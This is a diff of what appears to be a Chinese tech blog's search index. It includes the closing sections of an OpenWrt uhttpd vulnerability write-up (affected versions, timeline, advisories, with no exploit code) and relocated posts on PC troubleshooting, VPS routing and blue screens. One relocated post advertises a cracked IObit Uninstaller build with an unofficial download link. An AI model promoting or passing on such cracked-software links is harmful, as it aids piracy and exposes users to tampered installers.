+<li>2026-11-05  <code>93b05e0b</code> ：合入本次修复；12-13 公开 GHSA；12-21 随 25.12.7 发布。</li>
+</ul>
+<p>libubox 这套接口的错误处理非常隐蔽： <code>blobmsg_open_*</code>  失败只返回  <code>NULL</code> ，不打印日志也不触发断言； <code>blobmsg_add_*</code>  会返回负值，但周边代码很少检查。常规路由器的 list 响应只有几 KB，离 24 位长度上限（16 MiB）差距很大，直到重复 path 放大的组合被提出来，问题才暴露。</p>
+<h2 id="影响范围与版本检查"><a class="anchor" href="#影响范围与版本检查">#</a> 影响范围与版本检查</h2>
+<p>所有带  <code>uhttpd-mod-ubus</code>  的 OpenWrt 都受影响（代码自 2013 年）：</p>
+<ul>
+<li>25.12.7 起修复：uhttpd ≥  <code>2026.11.05~93b05e0b</code></li>
+<li>24.10 分支没有修：24.10.8 还是 uhttpd 2025.07.06，且 24.10 已 EOL，24.10.9 官方明确说不会修全</li>
+<li>23.05 及更早已 EOL，等于永久 day-0</li>
+<li>默认防火墙挡 WAN；攻击面是 LAN，或任何被放行到 web 端口的网段（guest WiFi、IoT 段）</li>
+<li>没装  <code>uhttpd-mod-ubus</code>  的设备不受影响</li>
+<li>目前仍无 CVE 编号，按 CVE 匹配的扫描器会漏</li>
+</ul>
+<figure class="highlight sh"><table><tr><td class="code"><pre><span class="line">opkg list-installed | grep uhttpd        <span class="comment"># 25.12 用 apk list -I | grep uhttpd</span></span><br><span class="line"><span class="comment"># 低于 2026.11.05~93b05e0b 的都在影响面内</span></span><br></pre></td></tr></table></figure>
+<h2 id="时间线"><a class="anchor" href="#时间线">#</a> 时间线</h2>
+<table>
+<thead>
+<tr>
+<th>日期</th>
+<th>事件</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>2013-06-04</td>
+<td><code>38aab519</code>  引入  <code>uh_ubus_list_cb</code>  的不检查 close</td>
+</tr>
+<tr>
+<td>2021-09-28</td>
+<td><code>51283f9</code>  只给外层  <code>o</code>  补了  <code>if (!o)</code></td>
+</tr>
+<tr>
+<td>2026-10-10</td>
+<td><code>64dcf47</code>  params 必须 string（GHSA-8m22-f4hp-hpp4）</td>
+</tr>
+<tr>
+<td>2026-11-05</td>
+<td><code>93b05e0b</code>  修复</td>
+</tr>
+<tr>
+<td>2026-12-13</td>
+<td>GHSA-788h-w5m4-j5xv 公开</td>
+</tr>
+<tr>
+<td>2026-12-21</td>
+<td>25.12.7 发布（uhttpd 2026.11.05~93b05e0b-r3）</td>
+</tr>
+<tr>
+<td>2026-12-24</td>
+<td>完成 25.12.6 / 25.12.7 环境复现与 libubox 独立测试</td>
+</tr>
+</tbody>
+</table>
+<h2 id="参考"><a class="anchor" href="#参考">#</a> 参考</h2>
+<ul>
+<li>GHSA-788h-w5m4-j5xv：<span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL29wZW53cnQvdWh0dHBkL3NlY3VyaXR5L2Fkdmlzb3JpZXMvR0hTQS03ODhoLXc1bTQtajV4dg==">https://github.com/openwrt/uhttpd/security/advisories/GHSA-788h-w5m4-j5xv</span></li>
+<li>修复提交 93b05e0b：<span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL29wZW53cnQvdWh0dHBkL2NvbW1pdC85M2IwNWUwYg==">https://github.com/openwrt/uhttpd/commit/93b05e0b</span></li>
+<li>参数校验提交 64dcf47：<span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL29wZW53cnQvdWh0dHBkL2NvbW1pdC82NGRjZjQ3YWE3Zjg0YWU2MGRiOWEzOTUwZTVjNGI4ZmJlNWVkNmYx">https://github.com/openwrt/uhttpd/commit/64dcf47aa7f84ae60db9a3950e5c4b8fbe5ed6f1</span></li>
+<li>libubox blob.c / blobmsg.c：<span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL29wZW53cnQvbGlidWJveA==">https://github.com/openwrt/libubox</span></li>
+<li>OpenWrt 25.12.7 发布说明：<span class="exturl" data-url="aHR0cHM6Ly9vcGVud3J0Lm9yZy9yZWxlYXNlcy8yNS4xMi9ub3Rlcy0yNS4xMi43">https://openwrt.org/releases/25.12/notes-25.12.7</span></li>
+</ul>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>OpenWrt</tag>
+        <tag>uhttpd</tag>
+        <tag>libubox</tag>
+        <tag>越界写</tag>
       </tags>
   </entry>
   <entry>
@@ -7155,6 +7155,195 @@
       </tags>
   </entry>
   <entry>
+    <title>最强卸载工具 IObit Uninstaller 特别版</title>
+    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
+    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
+<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
+<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
+<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
+<p><strong>更新日志</strong></p>
+<p>[v12.3]</p>
+<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
+<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
+<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
+<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
+<p>5. 修复了软件更新器中偶尔更新失败</p>
+<p>6. 修复了所有已知错误</p>
+<p><strong>版本特点</strong></p>
+<p>去效验、破解永久专业版，不便携绿色单文件</p>
+<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
+<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
+<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
+<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
+<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
+<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
+<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
+]]></content>
+  </entry>
+  <entry>
+    <title>电脑没有声音解决方案</title>
+    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E6%9C%89%E5%A3%B0%E9%9F%B3%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
+    <content><![CDATA[<p>电脑没有声音最常见的问题在于</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Uec4256d264e34cc48b99124154f2442fF.jpg" alt="img" /></p>
+<p>1. 系统组件没有打开<br />
+ 2. 没有安装对应的驱动程序</p>
+<p>（win10)</p>
+<p>第一步，请右键右下角的声音图标，选择声音疑难解答，根据提示操作</p>
+<p>操作完成后，请打开您的杀毒软件，把启动项的声卡驱动给启用一下，并且重启</p>
+<p>若还没有声音....</p>
+<p>第二步</p>
+<p>建议打开驱动精灵，找到您的声卡驱动，点更新或者重新安装</p>
+<p>第三步</p>
+<p>打开您的声卡驱动选择输出的设备</p>
+<p>第四步</p>
+<p>右键此电脑 / 我的电脑，选择管理 - 打开设备管理 - 选择声音输入和输出，右键该驱动，选择回退驱动试试。</p>
+<p>若还是没有声音，建议您到您电脑官网下载对应驱动，并且排除外接设备或者硬件问题</p>
+<p>那如果是您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您声卡的配置错误或者该硬件问题，建议您拿此硬件到其他设备尝试。</p>
+<p>那如果重装了，您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您硬件问题，建议您拿此硬件到其他设备尝试。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>声音</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>电脑没网络解决方案</title>
+    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E7%BD%91%E7%BB%9C%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
+    <content><![CDATA[<p>电脑没网络？电脑没网络请提供以下回答！<br />
+请务必跟进回答。<br />
+1. 请问您是路由器还是直连运营商网线宽带拨号？<br />
+2. 如上题，如果您是路由器，请问您手机连接同电脑路由器能上网吗？<br />
+（若是宽带拨号则忽略 2）<br />
+3. 您是 win 几的系统呢？<br />
+4. 请您打开您电脑的杀毒软件，找到该杀毒软件的断网修复，若是修复失败，请提供相关截图。<br />
+5. 在左下角开始菜单栏里面搜索 cmd，请（一定要以管理员身份运行（如果没找到管理员选项，请右键）），</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Ue6e7153dd4164fc8b41fc383c252ee57z.jpg" alt="img" /></p>
+<p>打开管理员的 CMD 后，请输入<br />
+ netsh winsock reset</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Ue8cd61bd3b804037a2a8fd40b26f3b5aC.jpg" alt="img" /><br />
+（注意符号注意空格，本条命令的绝对可以执行的，若是您无法执行，一定是您未按说明处理）<br />
+输入好以上命令后，请按回车等待，并且接着输入<br />
+ netsh int ip reset c： \ resetlog.txt</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U7e0f05848c7b48f3ab50d801202e605cV.jpg" alt="img" /><br />
+ 输入完成后按回车，等待，并且接着输入<br />
+ sfc /scannow</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U0c1fab96e88448ce9b28476225ac8995H.jpg" alt="img" /><br />
+ 输入完成后，等进度条百分百，并且如果您是 win10 系统，请右键右下方的网络图标选中疑难解答，若非，请直接重启</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U1d739ae7043a4258afa9f974220b8641F.jpg" alt="img" /><br />
+6. 请提供本地连接 - 详细信息的截图（不懂打开本地连接，请百度）</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Uca7b25e91e3644519c8cc990cd894499J.jpg" alt="img" /></p>
+<p><img data-src="https://ae01.alicdn.com/kf/U0f9657175ff24114bd724f5eec5f7f33Y.jpg" alt="img" /></p>
+<p>7. 请下载驱动精灵网卡版，然后重装网卡驱动<br />
+ 8. 把本地连接 - 属性 - ipv4 - 设为自动获取 ip 和自动获取 dns</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U36a95d91aac64dc88e2f2f958238c25eC.jpg" alt="img" /><img data-src="https://ae01.alicdn.com/kf/Ua12e86a04fbb4ebabb9af935b4b6f1a74.jpg" alt="img" /><br />
+9. 重启路由器<br />
+ 10. 笔记本电脑请按下 fn + 飞行模式图标或者 fn + 网络图标，看是否有网络，或者看您笔记本有没有物理按键禁用了网络。<br />
+如上解决方案，能解决百分之 99 的系统网络问题，若还是不行，可以尝试重装系统亦或者联系解决<br />
+如果您要联系解决，请务必跟进 1，2，3，4，6 发到群（325100701）里或者到问答社区提交问题 (<span class="exturl" data-url="aHR0cDovL2ltYWdlLndhd2FjbS5jb20=">image.wawacm.com</span>)!</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>网络</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>电脑重装系统教程</title>
+    <url>/2020/10/10/%E7%94%B5%E8%84%91%E9%87%8D%E8%A3%85%E7%B3%BB%E7%BB%9F%E6%95%99%E7%A8%8B/</url>
+    <content><![CDATA[<p>重装的前提：</p>
+<p><strong>1. 有一台可用的电脑</strong></p>
+<p><strong>2. 有一个 8G 以上的 U 盘</strong></p>
+<p>重装系统分如下几步：</p>
+<p><strong>1. 下载安装 PE</strong></p>
+<p><strong>2. 下载系统复制到 U 盘</strong></p>
+<p><strong>3. 进入 PE</strong></p>
+<p><strong>4. 分区（可选）</strong></p>
+<p><strong>5. 重装系统</strong></p>
+<p><strong>1. 下载安装 PE</strong></p>
+<p>我们这边使用的 PE 软件是大白菜，百度搜索大白菜 PE 重装，并且下载安装到电脑上</p>
+<p>将您的 U 盘插入电脑</p>
+<p>开始制作 PE</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U72a8d5a1cbea4f0981939463b08cf7f0x.jpg" alt="img" /></p>
+<p><strong>2. 下载系统复制到 U 盘</strong></p>
+<p><img data-src="https://ae01.alicdn.com/kf/U51bf6001ee644becb1f4a900cb122f5by.jpg" alt="img" /></p>
+<p>打开百度，搜索：“MSDN 我告诉你”，进到 MSDN 我告诉你官网，选择左边的操作系统，选择您想要重装的操作系统，这边以 WIN10 为例</p>
+<p>选中对应的操作系统后，选择对应的版本，点右边的详细信息，复制下面的 ea2k 链接到迅雷下载，下载完成后，把系统复制到 U 盘即可。</p>
+<p><strong>3. 进入 PE</strong></p>
+<p>将 U 盘插入需要重装的电脑上</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U1ab1aa4c43474493a4afead945802e40E.jpg" alt="img" /></p>
+<p>根据对应的电脑型号，选择对应的按键；</p>
+<p>例如我的电脑是联想笔记本，我就选择按 F12</p>
+<p>开机连续按 F12，进到这个画面</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U0e074de2d6d64ff5a91581d1be573883M.jpg" alt="img" /></p>
+<p>选择对应的 U 盘，回车即可，（若您无法进入到快捷热键启动界面，请百度您的主板型号 + 怎么设置 U 盘第一启动项）</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U2e6dd56589ba45838f20bed6652485f8k.jpg" alt="img" /></p>
+<p>默认情况下选择 WIN8PE 回车</p>
+<p>（若无法进入 WIN8PE，请选择兼容 PE）</p>
+<p><strong>4. 分区（可选）</strong></p>
+<p><strong>这一步是可选操作，若您不想分区，直接跳到第 5 步操作</strong></p>
+<p>进入到 PE 后，我们选择桌面的分区工具</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Uef173960936b4c6e8a15ecc948520e073.jpg" alt="img" /></p>
+<p>打开分区工具后，我们选择对应的硬盘，并且单击上方的快速分区</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Uf626b260451040e8b8a3af0ef8bc5ab0Z.jpg" alt="img" /></p>
+<p><img data-src="https://ae01.alicdn.com/kf/Ua7e8623405534b3bb276ff0c341d03acc.jpg" alt="img" /></p>
+<p><img data-src="https://ae01.alicdn.com/kf/U38d056847f574c48bed962629f1a931cu.jpg" alt="img" /></p>
+<p>这样就分区完成啦</p>
+<p>分区完成后建议重启，重新进入 PE</p>
+<p><strong>5. 重装系统</strong></p>
+<p>默认情况下进 PE 后会弹出大白菜 PE 装机工具，若没有弹出，请在桌面打开此工具</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U3830beac33a84193a5c4d73a338d29b0a.jpg" alt="img" /></p>
+<p>选择浏览，找到刚才复制到 U 盘的系统文件</p>
+<p>选中 C 盘</p>
+<p>单击确定</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U3c75f5853aff4dbd83e6f3d23cb8b304U.jpg" alt="img" /></p>
+<p>请务必确认增加引导和格式化分区已勾选了</p>
+<p>请一定要打勾</p>
+<p>然后点确定即可</p>
+<p>---------------------------------------------------------------</p>
+<p>到此重装就完成啦！！</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>重装</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>科普VPS的线路：163、CN2、GTT、Telia等线路知识</title>
+    <url>/2020/10/11/%E7%A7%91%E6%99%AEVPS%E7%9A%84%E7%BA%BF%E8%B7%AF%EF%BC%9A163%E3%80%81CN2%E3%80%81GTT%E3%80%81Telia%E7%AD%89%E7%BA%BF%E8%B7%AF%E7%9F%A5%E8%AF%86/</url>
+    <content><![CDATA[<h2 id="163骨干网"><a class="anchor" href="#163骨干网">#</a> 163 骨干网</h2>
+<p>163 骨干网也就是我们通常说的 AS4134 接入的带宽，是中国电信的骨干网，也就是我们经常看到 202.97 开头的路由，此网络负责了 90% 的电信业务负载（163 有电信整个海外出口的 90% 带宽容量）。<br />
+目前直接和 163 有 Peer 比如饭桶、QN、CERA 等机房，最近全 163 路由的机房都表现得不理想，其实并不是机房的问题，而是目前 163 回国方向非常拥堵（godaddy 啥的超大规模流量往国内攻击）导致大家都很不开心。但是也有机房采用 163 IN 的方向，OUT 使用其他运营商来解决，稍后说到。</p>
+<h2 id="美洲电信as36678"><a class="anchor" href="#美洲电信as36678">#</a> 美洲电信 AS36678</h2>
+<p>这是中国电信美洲分公司自己的 ASN 号码，实际上就比 4134 多了一跳，质量上和 4134 是一个级别（当然也不排除 36678 和 4134 的链路被打满就傻逼了）。 36678 的优点是接入灵活也有 Telia 接入能够解决美国本土一些的访问需求。36678 用美洲分公司直接运营，不需要经过电信集团公司审批，适合快速业务上线需求。</p>
+<h2 id="电信cn2-gt"><a class="anchor" href="#电信cn2-gt">#</a> 电信 CN2 GT</h2>
+<p>CN2 GT 是电信 CN2 产品线中的 global transit 的产品，CN2 GT 到中国国际出口拥有自己的单独线路，但是进入国内的还是使用的 163 出口。<br />
+接入 CN2 GT 的机房也比较多，例如 C3、ENZU、esited 等等，所以这也是最近为什么 C3 这些机房都出现了回国堵死的情况，因为实际上 CN2 GT 共享上的是 163 的出口，CN2 GT 并没有自己的中国出口。 这也是为什么 CN2 GT 会走到很多 202 的 163 骨干上去就是这个原因。</p>
+<h2 id="中国电信-cn2-gia"><a class="anchor" href="#中国电信-cn2-gia">#</a> 中国电信 CN2 GIA</h2>
+<p>这是电信号称的明星产品，和 CN2 GT 最大的区别在于，CN2 GIA 拥有独立的回国链路，属于轻度负载以保证访问品质。 这种带宽的质量应当是电信网络最好的，但是缺点也比较明显。 缺点一，整个 GIA 的出口带宽较小，容易在较大流量攻击的时候导致整个 GIA 网络波动，和攻击的随机性比较强一样，指不定什么时候抽一抽。 缺点二、价格相对较贵，价格是 CN2 GT 的 3 倍左右的售价。<br />
+当然对有些要求高又多金的客户来说，这肯定是不二的选择。</p>
+<h2 id="海外运营商"><a class="anchor" href="#海外运营商">#</a> 海外运营商</h2>
+<p>我们将 GTT、Telia、HE、NTT 等非中国的运营商统一称为海外运营商，这些运营商由于有庞大的用户基数，电信也希望自己的内容以及用户能较好的和这些资源进行交互，所以电信与海外运营商通过 163 骨干网做了非常多的 peer 节点，并且是免费给这些运营商提供的。</p>
+<p>这也就是为什么海外运营商可以非常廉价的将带宽卖给 IDC 使用，也不去区分中国方向。（这恰好和香港的策略是反的，香港运营商都需要高价向中国电信购买带宽，即便是 PCCW 这样的顶级运营商也不例外，所以香港我们可以看到纯中国方向的很贵） 联通和移动与海外运营商交换流量就更有意思了，联通、移动付费购买海外运营商的流量。<br />
+我这里主要谈一下海外运营商到中国的问题，由于海外运营商这种免费的交换策略以及海外运营商足够多的 peer、足够多的用户就导致了他们和中国方向的交换机端口 很容易出现拥堵的情况，也就是说他们还没有进入中国电信的网络就已经开始堵死，这也就是为什么 163 骨干不堵的时候部分运营商堵，原因就是他们和电信的交换机端口堵了（大部分原因是攻击过大导致，例如 CloudFlare 常年把 GTT 玩坏事一个道理）<br />
+当然海外运营商也有他的优势，现在攻击来自欧美方向的流量异常凶猛，数百 Gbps 的 DDoS 非常容易看到，但是这些海外运营商在欧美市场属于他们的本土业务，他们有非常强大的骨干网资源，所以 CERA 也接入了大量的 GTT、Telia、Zayo、Cogent、HE 等来清洗海外的流量。</p>
+<h2 id="163结合cn2-gia"><a class="anchor" href="#163结合cn2-gia">#</a> 163 结合 CN2 GIA</h2>
+<p>这是一种极少数 ISP 采用的方案，CN2 GIA 我们上面有提到拥有很小的骨干网，很容易因为攻击导致歇菜，所以 CERA 提供 163 IN 用来保障客户的业务不会因为攻击造成中断（大流量的攻击代价过大，都是用带宽来抗没有接近，所以 CERA 接入了 100G 的 4134 带宽来解决中国方向的流量），然后让 OUT 方向走 CN2 GIA 来提供最好的访问品质，例如 hostloc.com 就采用了这样的网络架构，前段有 163 以及海外运营商大容量网络提供流量清洗，回国有 CN2 GIA 保障业务质量，这目前基本上是最优的配置方案，没有之一。 这种特点依然是 GIA 带宽价格过高，不会有廉价的产品。<br />
+当然也有 163 结合海外运营商的玩法，有些时候某些海外 ISP 走的路由也不堵，也会把部分流量往这方面送。 因为 CN2 GIA 偶尔也有 BOOM 的时候。</p>
+<p>该文章转自可乐博客，原文地址 https://www.cokemine.com/vpspj.html</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>线路</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>常见电脑蓝屏解决方案</title>
     <url>/2023/03/19/%E5%B8%B8%E8%A7%81%E7%94%B5%E8%84%91%E8%93%9D%E5%B1%8F%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
     <content><![CDATA[<h3 id="前言本帖为工具帖-已经将win10代码按照首字母不同进行分类点击目录即可跳转-若存在未查询到的代码请在评论区留言完整代码将进行更新补全-代码会尽可能标注win7转化代码"><a class="anchor" href="#前言本帖为工具帖-已经将win10代码按照首字母不同进行分类点击目录即可跳转-若存在未查询到的代码请在评论区留言完整代码将进行更新补全-代码会尽可能标注win7转化代码">#</a> <strong>前言</strong>：本帖为工具帖。已经将 Win10 代码按照首字母不同进行分类点击目录即可跳转。若存在未查询到的代码请在评论区留言完整代码，将进行更新补全。代码会尽可能标注 Win7 转化代码。</h3>
@@ -7636,195 +7825,6 @@
 ]]></content>
       <tags>
         <tag>蓝屏</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>最强卸载工具 IObit Uninstaller 特别版</title>
-    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
-    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
-<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
-<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
-<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
-<p><strong>更新日志</strong></p>
-<p>[v12.3]</p>
-<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
-<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
-<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
-<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
-<p>5. 修复了软件更新器中偶尔更新失败</p>
-<p>6. 修复了所有已知错误</p>
-<p><strong>版本特点</strong></p>
-<p>去效验、破解永久专业版，不便携绿色单文件</p>
-<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
-<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
-<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
-<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
-<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
-<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
-<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
-]]></content>
-  </entry>
-  <entry>
-    <title>电脑没有声音解决方案</title>
-    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E6%9C%89%E5%A3%B0%E9%9F%B3%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
-    <content><![CDATA[<p>电脑没有声音最常见的问题在于</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uec4256d264e34cc48b99124154f2442fF.jpg" alt="img" /></p>
-<p>1. 系统组件没有打开<br />
- 2. 没有安装对应的驱动程序</p>
-<p>（win10)</p>
-<p>第一步，请右键右下角的声音图标，选择声音疑难解答，根据提示操作</p>
-<p>操作完成后，请打开您的杀毒软件，把启动项的声卡驱动给启用一下，并且重启</p>
-<p>若还没有声音....</p>
-<p>第二步</p>
-<p>建议打开驱动精灵，找到您的声卡驱动，点更新或者重新安装</p>
-<p>第三步</p>
-<p>打开您的声卡驱动选择输出的设备</p>
-<p>第四步</p>
-<p>右键此电脑 / 我的电脑，选择管理 - 打开设备管理 - 选择声音输入和输出，右键该驱动，选择回退驱动试试。</p>
-<p>若还是没有声音，建议您到您电脑官网下载对应驱动，并且排除外接设备或者硬件问题</p>
-<p>那如果是您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您声卡的配置错误或者该硬件问题，建议您拿此硬件到其他设备尝试。</p>
-<p>那如果重装了，您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您硬件问题，建议您拿此硬件到其他设备尝试。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>声音</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>电脑没网络解决方案</title>
-    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E7%BD%91%E7%BB%9C%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
-    <content><![CDATA[<p>电脑没网络？电脑没网络请提供以下回答！<br />
-请务必跟进回答。<br />
-1. 请问您是路由器还是直连运营商网线宽带拨号？<br />
-2. 如上题，如果您是路由器，请问您手机连接同电脑路由器能上网吗？<br />
-（若是宽带拨号则忽略 2）<br />
-3. 您是 win 几的系统呢？<br />
-4. 请您打开您电脑的杀毒软件，找到该杀毒软件的断网修复，若是修复失败，请提供相关截图。<br />
-5. 在左下角开始菜单栏里面搜索 cmd，请（一定要以管理员身份运行（如果没找到管理员选项，请右键）），</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Ue6e7153dd4164fc8b41fc383c252ee57z.jpg" alt="img" /></p>
-<p>打开管理员的 CMD 后，请输入<br />
- netsh winsock reset</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Ue8cd61bd3b804037a2a8fd40b26f3b5aC.jpg" alt="img" /><br />
-（注意符号注意空格，本条命令的绝对可以执行的，若是您无法执行，一定是您未按说明处理）<br />
-输入好以上命令后，请按回车等待，并且接着输入<br />
- netsh int ip reset c： \ resetlog.txt</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U7e0f05848c7b48f3ab50d801202e605cV.jpg" alt="img" /><br />
- 输入完成后按回车，等待，并且接着输入<br />
- sfc /scannow</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U0c1fab96e88448ce9b28476225ac8995H.jpg" alt="img" /><br />
- 输入完成后，等进度条百分百，并且如果您是 win10 系统，请右键右下方的网络图标选中疑难解答，若非，请直接重启</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U1d739ae7043a4258afa9f974220b8641F.jpg" alt="img" /><br />
-6. 请提供本地连接 - 详细信息的截图（不懂打开本地连接，请百度）</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uca7b25e91e3644519c8cc990cd894499J.jpg" alt="img" /></p>
-<p><img data-src="https://ae01.alicdn.com/kf/U0f9657175ff24114bd724f5eec5f7f33Y.jpg" alt="img" /></p>
-<p>7. 请下载驱动精灵网卡版，然后重装网卡驱动<br />
- 8. 把本地连接 - 属性 - ipv4 - 设为自动获取 ip 和自动获取 dns</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U36a95d91aac64dc88e2f2f958238c25eC.jpg" alt="img" /><img data-src="https://ae01.alicdn.com/kf/Ua12e86a04fbb4ebabb9af935b4b6f1a74.jpg" alt="img" /><br />
-9. 重启路由器<br />
- 10. 笔记本电脑请按下 fn + 飞行模式图标或者 fn + 网络图标，看是否有网络，或者看您笔记本有没有物理按键禁用了网络。<br />
-如上解决方案，能解决百分之 99 的系统网络问题，若还是不行，可以尝试重装系统亦或者联系解决<br />
-如果您要联系解决，请务必跟进 1，2，3，4，6 发到群（325100701）里或者到问答社区提交问题 (<span class="exturl" data-url="aHR0cDovL2ltYWdlLndhd2FjbS5jb20=">image.wawacm.com</span>)!</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>网络</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>电脑重装系统教程</title>
-    <url>/2020/10/10/%E7%94%B5%E8%84%91%E9%87%8D%E8%A3%85%E7%B3%BB%E7%BB%9F%E6%95%99%E7%A8%8B/</url>
-    <content><![CDATA[<p>重装的前提：</p>
-<p><strong>1. 有一台可用的电脑</strong></p>
-<p><strong>2. 有一个 8G 以上的 U 盘</strong></p>
-<p>重装系统分如下几步：</p>
-<p><strong>1. 下载安装 PE</strong></p>
-<p><strong>2. 下载系统复制到 U 盘</strong></p>
-<p><strong>3. 进入 PE</strong></p>
-<p><strong>4. 分区（可选）</strong></p>
-<p><strong>5. 重装系统</strong></p>
-<p><strong>1. 下载安装 PE</strong></p>
-<p>我们这边使用的 PE 软件是大白菜，百度搜索大白菜 PE 重装，并且下载安装到电脑上</p>
-<p>将您的 U 盘插入电脑</p>
-<p>开始制作 PE</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U72a8d5a1cbea4f0981939463b08cf7f0x.jpg" alt="img" /></p>
-<p><strong>2. 下载系统复制到 U 盘</strong></p>
-<p><img data-src="https://ae01.alicdn.com/kf/U51bf6001ee644becb1f4a900cb122f5by.jpg" alt="img" /></p>
-<p>打开百度，搜索：“MSDN 我告诉你”，进到 MSDN 我告诉你官网，选择左边的操作系统，选择您想要重装的操作系统，这边以 WIN10 为例</p>
-<p>选中对应的操作系统后，选择对应的版本，点右边的详细信息，复制下面的 ea2k 链接到迅雷下载，下载完成后，把系统复制到 U 盘即可。</p>
-<p><strong>3. 进入 PE</strong></p>
-<p>将 U 盘插入需要重装的电脑上</p>
